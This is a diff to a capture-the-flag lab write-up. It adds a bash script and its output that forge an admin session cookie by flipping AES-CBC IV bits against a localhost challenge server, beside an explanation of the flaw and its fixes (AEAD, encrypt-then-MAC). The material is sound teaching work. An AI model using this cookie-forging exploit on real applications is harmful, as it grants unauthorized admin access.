@@ -136,6 +136,45 @@ login: {'note': 'session cookie set', 'plaintext_format': 'role=guest;user=<name
 
 **Why it works:** CBC provides confidentiality only; it's malleable. The server never verified integrity. Fix: an AEAD mode (AES-GCM, ChaCha20-Poly1305), or encrypt-then-MAC with HMAC verified *before* decryption. Better still, use a vetted library (itsdangerous, Fernet).
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s42 -->
+_File: `challenges/web/scripts/lab/solves/s42_cbc.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 42 AES-CBC bit flipping from a Kali terminal: the cookie is hex(IV || ciphertext); XOR IV bytes 5-9 with
+# "guest" XOR "admin" (python3 one-liner for the byte math) and resend with curl.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; J=/tmp/wk/w42.jar; rm -f $J
+curl -s -c $J "$T/crypto/login?user=player" | jq -c .
+c=$(awk '$6=="enc_session"{print $7}' $J); echo "[*] cookie: ${#c} hex chars = $(( ${#c} / 2 )) bytes (16 IV + blocks)"
+curl -s -b $J $T/crypto/whoami | jq -c .
+forged=$(python3 -c "
+c = bytearray.fromhex('$c')
+for i, (a, b) in enumerate(zip(b'guest', b'admin')): c[5 + i] ^= a ^ b
+print(c.hex())")
+curl -s -b "enc_session=$forged" $T/crypto/whoami | tee /tmp/wk/w42; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w42 | head -1)"
+```
+<!-- END demo-kali s42 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s42 -->
+```text
+$ bash solves/s42_cbc.sh
+{"note":"session cookie set","plaintext_format":"role=guest;user=<name>;ts=<n>"}
+[*] cookie: 128 hex chars = 64 bytes (16 IV + blocks)
+{"role":"guest"}
+{"flag":"FLAG{cbc_bitflip_made_me_admin}","role":"admin"}
+
+[+] FLAG: FLAG{cbc_bitflip_made_me_admin}
+```
+<!-- END demo-kali-output s42 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
